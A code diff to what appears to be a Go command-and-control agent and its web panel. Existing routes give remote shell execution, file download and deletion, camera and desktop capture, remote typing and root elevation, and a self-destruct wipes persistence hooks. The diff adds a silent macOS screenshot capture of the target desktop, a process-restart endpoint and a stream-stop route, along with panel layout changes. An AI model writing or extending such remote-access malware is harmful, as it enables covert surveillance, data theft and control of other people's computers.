@@ -1328,6 +1328,20 @@ func handleTunnelRequest(req TunnelRequest) {
 		selfDestruct()
 		responseBody = `{"success":true,"status":"SELF_DESTRUCTED"}`
 		contentType = "application/json"
+	} else if path == "/restart-server" || strings.HasSuffix(path, "/restart-server") {
+		responseBody = `{"success":true,"status":"RESTARTING"}`
+		contentType = "application/json"
+		go func() {
+			time.Sleep(500 * time.Millisecond)
+			exe, err := os.Executable()
+			if err == nil {
+				cmd := exec.Command(exe, os.Args[1:]...)
+				cmd.Stdout = os.Stdout
+				cmd.Stderr = os.Stderr
+				_ = cmd.Start()
+			}
+			os.Exit(0)
+		}()
 	} else if !isSessionAuth && !strings.Contains(path, "/c2/header") && !strings.Contains(path, "/c2/apple") && !strings.Contains(path, "/c2/windows") && !strings.Contains(path, "/c2/linux") && !strings.HasSuffix(path, "/ghost/frame") && !strings.HasSuffix(path, "/camera/frame") && !strings.HasSuffix(path, "/files/view") && !strings.HasSuffix(path, "/files/download") && !strings.HasSuffix(path, "/files/search") && !strings.HasSuffix(path, "/files/delete") && !strings.HasSuffix(path, "/terminal/exec") {
 		if key != "" && key != c2Passcode {
 			responseBody = renderLoginPage("INVALID C2 PASSCODE // ACCESS DENIED")
@@ -1366,6 +1380,12 @@ func handleTunnelRequest(req TunnelRequest) {
 		case path == "/ghost/type" || strings.HasSuffix(path, "/ghost/type"):
 			handleGhostType(queryParams, req.Body)
 			responseBody = `{"success":true,"status":"TYPED"}`
+			contentType = "application/json"
+		case path == "/ghost/stop" || strings.HasSuffix(path, "/ghost/stop"):
+			desktopFrameMutex.Lock()
+			latestDesktopFrame = nil
+			desktopFrameMutex.Unlock()
+			responseBody = `{"success":true,"status":"STREAM_STOPPED"}`
 			contentType = "application/json"
 		case path == "/ghost/frame" || strings.HasSuffix(path, "/ghost/frame"):
 			imgBytes := captureDesktopScreenshot()
@@ -2090,6 +2110,20 @@ func captureDesktopScreenshot() []byte {
 			desktopFrameMutex.Unlock()
 			return data
 		}
+
+		tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_screen.jpg")
+		cmd := exec.Command("screencapture", "-x", "-t", "jpg", tmpFile)
+		_ = cmd.Run()
+		data, err := os.ReadFile(tmpFile)
+		_ = os.Remove(tmpFile)
+		if err == nil && len(data) > 0 {
+			desktopFrameMutex.Lock()
+			latestDesktopFrame = data
+			lastDesktopCaptureTime = time.Now()
+			desktopFrameMutex.Unlock()
+			return data
+		}
+
 		desktopFrameMutex.Lock()
 		cachedData := latestDesktopFrame
 		desktopFrameMutex.Unlock()
@@ -2483,6 +2517,8 @@ func renderNavHeader(activeTab string, key string) string {
 	@media (max-width: 768px) {
 		.c2-header-img { width: 90%% !important; max-width: 360px !important; margin: 0 auto 4px auto !important; }
 		.desktop-agent-nav-card { margin-top: 10px !important; }
+		.desktop-agent-nav-card .nav { display: flex !important; flex-wrap: wrap !important; justify-content: center !important; gap: 6px !important; }
+		.desktop-agent-nav-card .nav a { flex: 0 1 calc(33.33%% - 6px) !important; min-width: 80px !important; padding: 6px 4px !important; font-size: 0.68rem !important; text-align: center !important; box-sizing: border-box !important; }
 		.footer-card { margin-top: 2px !important; margin-bottom: 8px !important; }
 		.card:last-of-type { margin-bottom: 2px !important; }
 	}
@@ -2518,8 +2554,9 @@ func renderSessionCard() string {
 	return fmt.Sprintf(`
   <div class="card" style="border-left: 3px solid var(--danger); text-align: left !important; margin-top: 10px;">
     <h2 style="color: var(--danger); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px; letter-spacing: 1.5px; text-align: left !important;">EMERGENCY_PROTOCOL</h2>
-    <div style="display: flex; justify-content: flex-start !important; gap: 15px; flex-wrap: wrap;">
+    <div style="display: flex; justify-content: flex-start !important; gap: 12px; flex-wrap: wrap;">
       <button onclick="logoutSession()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important;">LOGOUT</button>
+      <button onclick="confirmRestartServer()" class="btn btn-small" style="border-color: var(--neon-yellow); color: var(--neon-yellow); background: rgba(255, 255, 0, 0.1); font-family: 'Orbitron', sans-serif !important;">RESTART SERVER</button>
       <button onclick="confirmSelfDestruct()" class="btn btn-small" style="border-color: var(--danger); color: var(--danger); background: rgba(255, 49, 49, 0.15); font-family: 'Orbitron', sans-serif !important;">SELF DESTRUCT</button>
     </div>
   </div>
@@ -2528,6 +2565,19 @@ func renderSessionCard() string {
     document.cookie = 'c2_session=; expires=Thu, 01 Jan 1970 00:00:00 UTC; path=/;';
     sessionStorage.removeItem('c2_passcode');
     window.location.href = 'terminal';
+  }
+  function confirmRestartServer() {
+    if (confirm('RESTART DESKTOP AGENT: Execute process restart? The agent server will shut down and relaunch immediately.')) {
+      fetch('/restart-server', { method: 'POST' })
+      .then(() => {
+        alert('RESTART DISPATCHED: Desktop Agent process restarting...');
+        setTimeout(() => location.reload(), 2500);
+      })
+      .catch(() => {
+        alert('Restart dispatched. Reloading in 3 seconds...');
+        setTimeout(() => location.reload(), 3000);
+      });
+    }
   }
   function confirmSelfDestruct() {
     if (confirm('CRITICAL WARNING: Execute Self-Destruct? This will permanently erase all system auto-persistence hooks and terminate the desktop agent process.')) {
@@ -2558,10 +2608,10 @@ func renderTerminalPage(key string) string {
 	sudoMutex.Unlock()
 
 	sudoBtnStyle := `border-color: var(--danger); color: var(--danger); background: rgba(255, 49, 49, 0.12);`
-	sudoBtnText := "ELEVATE ROOT (SUDO)"
+	sudoBtnText := "ELEVATE ROOT"
 	if isRootActive {
 		sudoBtnStyle = `border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.15); font-weight: bold;`
-		sudoBtnText = "ROOT ACTIVE [SUDO]"
+		sudoBtnText = "ROOT ACTIVE"
 	}
 
 	html := fmt.Sprintf(`<!DOCTYPE html>
@@ -2632,10 +2682,10 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
         <input id="shell-cmd" type="text" autocapitalize="none" autocomplete="off" spellcheck="false" placeholder="enter command..." style="background: transparent !important; border: none !important; outline: none !important; color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; flex-grow: 1; padding: 5px 0;">
       </div>
     </div>
-    <div style="margin-top: 15px; display: flex; justify-content: center; gap: 10px; flex-wrap: wrap;">
-      <button onclick="executeShell()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important;">EXECUTE</button>
-      <button onclick="document.getElementById('shell-output').innerHTML=''" class="btn btn-small" style="border-color: #333; color: #888; font-family: 'Orbitron', sans-serif !important;">CLEAR_SCREEN</button>
-      <button id="sudo-btn" onclick="elevateRoot()" class="btn btn-small" style="%s font-family: 'Orbitron', sans-serif !important;">%s</button>
+    <div style="margin-top: 15px; margin-left: auto; margin-right: auto; max-width: 520px; display: flex; justify-content: center; gap: 10px; flex-wrap: nowrap; width: 100%%; box-sizing: border-box;">
+      <button onclick="executeShell()" class="btn btn-small" style="flex: 1; border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 8px 12px !important; font-size: 0.72rem !important; white-space: nowrap !important;">EXECUTE</button>
+      <button onclick="document.getElementById('shell-output').innerHTML=''" class="btn btn-small" style="flex: 1; border-color: #333; color: #888; font-family: 'Orbitron', sans-serif !important; padding: 8px 12px !important; font-size: 0.72rem !important; white-space: nowrap !important;">CLEAR_SCREEN</button>
+      <button id="sudo-btn" onclick="elevateRoot()" class="btn btn-small" style="flex: 1; %s font-family: 'Orbitron', sans-serif !important; padding: 8px 12px !important; font-size: 0.72rem !important; white-space: nowrap !important;">%s</button>
     </div>
     <div style="display:flex; gap:8px; flex-wrap:wrap; justify-content:center; margin-top:15px; width:100%%;">
       <button onclick="sendQuickCmd('sysinfo')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">SYSTEM INFO</button>
@@ -2754,7 +2804,7 @@ function executeShell() {
         sudoBtn.style.color = 'var(--neon-green)';
         sudoBtn.style.background = 'rgba(57, 255, 20, 0.15)';
         sudoBtn.style.fontWeight = 'bold';
-        sudoBtn.innerText = 'ROOT ACTIVE [SUDO]';
+        sudoBtn.innerText = 'ROOT ACTIVE';
       }
     } else {
       if (prompt && data.pwd) {
@@ -2766,7 +2816,7 @@ function executeShell() {
         sudoBtn.style.color = 'var(--danger)';
         sudoBtn.style.background = 'rgba(255, 49, 49, 0.12)';
         sudoBtn.style.fontWeight = 'normal';
-        sudoBtn.innerText = 'ELEVATE ROOT (SUDO)';
+        sudoBtn.innerText = 'ELEVATE ROOT';
       }
     }
   })
@@ -2845,11 +2895,10 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 
 /* PC Layout Styling */
 .ghost-viewport-box {
-  margin: 15px auto;
+  margin: 20px auto;
   width: 100%%;
-  max-width: 860px;
-  min-height: 440px;
-  max-height: 58vh;
+  max-width: 1080px;
+  min-height: 560px;
   touch-action: none !important;
   user-select: none !important;
   -webkit-user-select: none !important;
@@ -2873,7 +2922,74 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   justify-content: center;
   margin: 12px auto;
   width: 100%%;
-  max-width: 860px;
+  max-width: 680px;
+}
+
+#pc-fullscreen-btn {
+  display: flex !important;
+}
+
+.reset-zoom-btn {
+  display: none !important;
+}
+
+.fullscreen-scroll-overlay {
+  display: none !important;
+  position: absolute;
+  right: 18px;
+  top: 50%%;
+  transform: translateY(-50%%);
+  flex-direction: column;
+  gap: 12px;
+  z-index: 100;
+  pointer-events: auto;
+}
+
+.ghost-viewport-box:fullscreen .fullscreen-scroll-overlay,
+.ghost-viewport-box:-webkit-full-screen .fullscreen-scroll-overlay {
+  display: flex !important;
+}
+
+.fs-scroll-btn {
+  width: 48px;
+  height: 48px;
+  padding: 0 !important;
+  border-color: var(--neon-cyan) !important;
+  color: var(--neon-cyan) !important;
+  background: rgba(4, 10, 18, 0.85) !important;
+  backdrop-filter: blur(8px);
+  font-size: 1.3rem !important;
+  display: flex;
+  align-items: center;
+  justify-content: center;
+  border-radius: 12px !important;
+  box-shadow: 0 0 15px rgba(0, 242, 255, 0.3);
+  cursor: pointer;
+}
+
+.ghost-viewport-box:fullscreen {
+  width: 100vw !important;
+  height: 100vh !important;
+  max-width: 100vw !important;
+  max-height: 100vh !important;
+  min-height: 100vh !important;
+  border: none !important;
+  border-radius: 0 !important;
+  margin: 0 !important;
+  padding: 0 !important;
+  background: #000 !important;
+}
+.ghost-viewport-box:-webkit-full-screen {
+  width: 100vw !important;
+  height: 100vh !important;
+  max-width: 100vw !important;
+  max-height: 100vh !important;
+  min-height: 100vh !important;
+  border: none !important;
+  border-radius: 0 !important;
+  margin: 0 !important;
+  padding: 0 !important;
+  background: #000 !important;
 }
 
 .mobile-touchpad-container {
@@ -2882,6 +2998,15 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 
 /* Mobile Layout Styling */
 @media (max-width: 768px) {
+  #pc-fullscreen-btn {
+    display: none !important;
+  }
+  .reset-zoom-btn {
+    display: flex !important;
+  }
+  .fullscreen-scroll-overlay {
+    display: none !important;
+  }
   .ghost-viewport-box {
     min-height: 280px !important;
     max-height: 52vh !important;
@@ -2893,7 +3018,10 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
   }
   .mobile-touchpad-container {
     display: flex !important;
-    margin: 12px auto !important;
+    margin-top: 1.5cm !important;
+    margin-bottom: 12px !important;
+    margin-left: auto !important;
+    margin-right: auto !important;
     width: 100%% !important;
     max-width: 1040px !important;
     gap: 10px !important;
@@ -2920,12 +3048,18 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
           <path d="M3 3L10.07 19.97L13.58 12.58L20.97 9.07L3 3Z" fill="#00f2ff" stroke="#000" stroke-width="1.5" stroke-linejoin="round"/>
         </svg>
       </div>
+
+      <!-- Floating Scroll Overlay inside Fullscreen / Screen Feed Box -->
+      <div class="fullscreen-scroll-overlay">
+        <button type="button" onclick="dispatchBtnScroll('up')" class="btn btn-small fs-scroll-btn" title="Scroll Up">▲</button>
+        <button type="button" onclick="dispatchBtnScroll('down')" class="btn btn-small fs-scroll-btn" title="Scroll Down">▼</button>
+      </div>
     </div>
 
-    <!-- Dedicated PC Scroll Controls -->
+    <!-- Dedicated PC Scroll Controls (Full Width of Viewport Box) -->
     <div class="pc-scroll-bar">
-      <button type="button" onclick="dispatchBtnScroll('up')" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.1) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.8rem !important; padding: 10px 0 !important;">▲ SCROLL UP</button>
-      <button type="button" onclick="dispatchBtnScroll('down')" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.1) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.8rem !important; padding: 10px 0 !important;">▼ SCROLL DOWN</button>
+      <button type="button" onclick="dispatchBtnScroll('up')" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.1) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.75rem !important; padding: 10px 0 !important;">▲ SCROLL UP</button>
+      <button type="button" onclick="dispatchBtnScroll('down')" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.1) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.75rem !important; padding: 10px 0 !important;">▼ SCROLL DOWN</button>
     </div>
 
     <!-- Mobile Touchpad & Scroll Buttons Container (Positioned Directly Below Screen Feed) -->
@@ -2942,8 +3076,8 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
 
         <!-- Dedicated Left / Right Click Buttons -->
         <div style="display: flex; gap: 8px; width: 100%%;">
-          <button type="button" onclick="dispatchVirtualClick('left')" class="btn btn-small" style="flex: 1; border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.12) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.72rem !important; padding: 10px 0 !important; border-radius: 8px !important;">LEFT CLICK</button>
-          <button type="button" onclick="dispatchVirtualClick('right')" class="btn btn-small" style="flex: 1; border-color: var(--neon-yellow) !important; color: var(--neon-yellow) !important; background: rgba(255, 255, 0, 0.12) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.72rem !important; padding: 10px 0 !important; border-radius: 8px !important;">RIGHT CLICK</button>
+          <button type="button" onclick="dispatchVirtualClick('left')" class="btn btn-small" style="flex: 1; border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.12) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.75rem !important; padding: 10px 0 !important; border-radius: 8px !important;">LEFT CLICK</button>
+          <button type="button" onclick="dispatchVirtualClick('right')" class="btn btn-small" style="flex: 1; border-color: var(--neon-yellow) !important; color: var(--neon-yellow) !important; background: rgba(255, 255, 0, 0.12) !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.75rem !important; padding: 10px 0 !important; border-radius: 8px !important;">RIGHT CLICK</button>
         </div>
       </div>
 
@@ -2954,17 +3088,18 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
       </div>
     </div>
 
-    <!-- Single Row Controls: START STREAM, RESET, SCREENSHOT (Positioned Above Text Input) -->
-    <div style="display: flex; gap: 8px; justify-content: center; align-items: center; width: 100%%; max-width: 860px; margin: 15px auto 0 auto; flex-wrap: nowrap;">
-      <button id="ghost-toggle-btn" onclick="toggleGhostStream()" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">START STREAM</button>
-      <button onclick="adjustZoom(0)" class="btn btn-small" style="flex: 1; border-color: #555; color: #aaa; background: transparent; font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">RESET (<span id="zoom-val">100%%</span>)</button>
-      <button onclick="snapGhostScreenshot()" class="btn btn-small" style="flex: 1; border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.72rem !important; white-space: nowrap !important;">SCREENSHOT</button>
+    <!-- Single Row Controls: START STREAM, RESET (Mobile Only), SCREENSHOT, FULL SCREEN (PC Only) -->
+    <div style="display: flex; gap: 8px; justify-content: center; align-items: center; width: 100%%; max-width: 680px; margin: 15px auto 0 auto; flex-wrap: nowrap;">
+      <button id="ghost-toggle-btn" onclick="toggleGhostStream()" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important; white-space: nowrap !important;">START STREAM</button>
+      <button onclick="adjustZoom(0)" class="btn btn-small reset-zoom-btn" style="display: none !important; flex: 1; border-color: #555; color: #aaa; background: transparent; font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important; white-space: nowrap !important;">RESET (<span id="zoom-val">100%%</span>)</button>
+      <button onclick="snapGhostScreenshot()" class="btn btn-small" style="flex: 1; border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important; white-space: nowrap !important;">SCREENSHOT</button>
+      <button id="pc-fullscreen-btn" type="button" onclick="togglePcFullscreen()" class="btn btn-small" style="flex: 1; border-color: var(--neon-cyan) !important; color: var(--neon-cyan) !important; background: rgba(0, 242, 255, 0.08) !important; font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important; white-space: nowrap !important;">⛶ FULL SCREEN</button>
     </div>
 
-    <!-- Auto-Expanding Remote Text Input Box (Positioned Below Action Buttons) -->
-    <div style="margin: 15px auto 10px auto; width: 100%%; max-width: 860px; display: flex; gap: 10px; align-items: flex-end; box-sizing: border-box;">
+    <!-- Auto-Expanding Remote Text Input Box (Matched to 680px Length of 3 Buttons Above) -->
+    <div style="margin: 15px auto 10px auto; width: 100%%; max-width: 680px; display: flex; gap: 10px; align-items: flex-end; box-sizing: border-box;">
       <textarea id="remote-text-input" rows="1" oninput="autoExpandInput(this)" onkeydown="if(event.key==='Enter'&&!event.shiftKey){event.preventDefault();sendTargetText();}" placeholder="Type text to dispatch onto target computer..." style="flex: 1; padding: 12px 16px; background: rgba(4, 8, 12, 0.75); border: 1px solid var(--neon-cyan); color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.85rem; border-radius: 8px; outline: none; box-sizing: border-box; min-height: 44px; max-height: 180px; resize: none; overflow-y: auto; line-height: 1.4;"></textarea>
-      <button type="button" onclick="sendTargetText()" class="btn btn-small" style="border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.1) !important; padding: 0 20px !important; height: 44px !important; font-family: 'Orbitron', sans-serif !important; flex-shrink: 0; display: inline-flex; align-items: center; justify-content: center;">SEND TEXT</button>
+      <button type="button" onclick="sendTargetText()" class="btn btn-small" style="border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.1) !important; padding: 0 24px !important; height: 44px !important; font-family: 'Orbitron', sans-serif !important; font-size: 0.75rem !important; flex-shrink: 0; display: inline-flex; align-items: center; justify-content: center;">SEND TEXT</button>
     </div>
 
     <div id="ghost-status" style="margin-top: 15px; font-size: 0.72rem; color: #888; font-family: monospace;">STATUS: READY</div>
@@ -3008,6 +3143,7 @@ function adjustZoom(delta) {
 }
 
 function dispatchBtnScroll(dir) {
+  if (!ghostStreamActive) return;
   const dy = (dir === 'up') ? 6 : -6;
   fetch(getEndpointUrl('ghost/scroll?dy=' + dy));
   const statusEl = document.getElementById('ghost-status');
@@ -3020,6 +3156,7 @@ function dispatchBtnScroll(dir) {
 let lastDispatchClickTime = 0;
 
 function dispatchVirtualClick(btnType) {
+  if (!ghostStreamActive) return;
   const now = Date.now();
   if (now - lastDispatchClickTime < 250) return;
   lastDispatchClickTime = now;
@@ -3067,6 +3204,7 @@ window.addEventListener('DOMContentLoaded', function() {
   const feed = document.getElementById('desktop-feed');
   if (feed) {
     feed.addEventListener('wheel', function(e) {
+      if (!ghostStreamActive) return;
       e.preventDefault();
       const dy = e.deltaY > 0 ? -4 : 4;
       fetch(getEndpointUrl('ghost/scroll?dy=' + dy));
@@ -3074,6 +3212,7 @@ window.addEventListener('DOMContentLoaded', function() {
 
     feed.addEventListener('click', function(e) {
       e.preventDefault();
+      if (!ghostStreamActive) return;
       const now = Date.now();
       if (now - lastDispatchClickTime < 250) return;
       lastDispatchClickTime = now;
@@ -3266,7 +3405,57 @@ window.addEventListener('DOMContentLoaded', function() {
       if (e.touches.length === 0) isPanning = false;
     });
   }
+
+  window.addEventListener('beforeunload', function() {
+    if (ghostStreamActive) toggleGhostStream();
+  });
+
+  window.addEventListener('pagehide', function() {
+    if (ghostStreamActive) toggleGhostStream();
+  });
+
+  document.addEventListener('visibilitychange', function() {
+    if (document.hidden && ghostStreamActive) {
+      toggleGhostStream();
+    }
+  });
 });
+
+function togglePcFullscreen() {
+  const box = document.querySelector('.ghost-viewport-box');
+  if (!box) return;
+
+  if (!document.fullscreenElement && !document.webkitFullscreenElement) {
+    if (box.requestFullscreen) {
+      box.requestFullscreen();
+    } else if (box.webkitRequestFullscreen) {
+      box.webkitRequestFullscreen();
+    }
+  } else {
+    if (document.exitFullscreen) {
+      document.exitFullscreen();
+    } else if (document.webkitExitFullscreen) {
+      document.webkitExitFullscreen();
+    }
+  }
+}
+
+function onFullscreenChange() {
+  const btn = document.getElementById('pc-fullscreen-btn');
+  if (!btn) return;
+  if (document.fullscreenElement || document.webkitFullscreenElement) {
+    btn.innerText = '⛶ EXIT FULLSCREEN';
+    btn.style.borderColor = 'var(--danger)';
+    btn.style.color = 'var(--danger)';
+  } else {
+    btn.innerText = '⛶ FULL SCREEN';
+    btn.style.borderColor = 'var(--neon-green)';
+    btn.style.color = 'var(--neon-green)';
+  }
+}
+
+document.addEventListener('fullscreenchange', onFullscreenChange);
+document.addEventListener('webkitfullscreenchange', onFullscreenChange);
 
 function dispatchScroll(dir) {
   const statusEl = document.getElementById('ghost-status');
@@ -3375,6 +3564,7 @@ function toggleGhostStream() {
 
   if (ghostStreamActive) {
     ghostStreamActive = false;
+    fetch(getEndpointUrl('ghost/stop'), { method: 'POST' }).catch(() => {});
     if (vc) vc.style.display = 'none';
     if (btn) {
       btn.innerText = 'START STREAM';
@@ -3563,7 +3753,7 @@ body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !im
     </div>
 
     <!-- 2-Line Optics Controls Layout -->
-    <div style="display: flex; flex-direction: column; gap: 10px; width: 100%%; max-width: 860px; margin: 15px auto 0 auto;">
+    <div style="display: flex; flex-direction: column; gap: 10px; width: 100%%; max-width: 480px; margin: 15px auto 0 auto;">
       <!-- Line 1: Stream Controls -->
       <div style="display: flex; gap: 10px; width: 100%%; justify-content: center;">
         <button id="optics-toggle-btn" onclick="toggleOpticsStream()" class="btn btn-small" style="flex: 1; border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important; padding: 10px 0 !important; font-size: 0.75rem !important;">START STREAM</button>
@@ -3734,6 +3924,20 @@ function getEndpointUrl(endpoint) {
 }
 
 let opticsStreamActive = false;
+
+window.addEventListener('beforeunload', function() {
+  if (opticsStreamActive) toggleOpticsStream();
+});
+
+window.addEventListener('pagehide', function() {
+  if (opticsStreamActive) toggleOpticsStream();
+});
+
+document.addEventListener('visibilitychange', function() {
+  if (document.hidden && opticsStreamActive) {
+    toggleOpticsStream();
+  }
+});
 
 function refreshOptics() {
   if (!opticsStreamActive) return;
@@ -4076,7 +4280,7 @@ func renderDevicePage(key string) string {
 		privilegeStr = "ROOT / ADMINISTRATOR (ELEVATED)"
 		privColor = "var(--danger)"
 		sudoHwStyle = "border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.15) !important; font-weight: bold;"
-		sudoHwText = "ROOT ACTIVE [SUDO]"
+		sudoHwText = "ROOT ACTIVE"
 	}
 
 	return fmt.Sprintf(`<!DOCTYPE html>
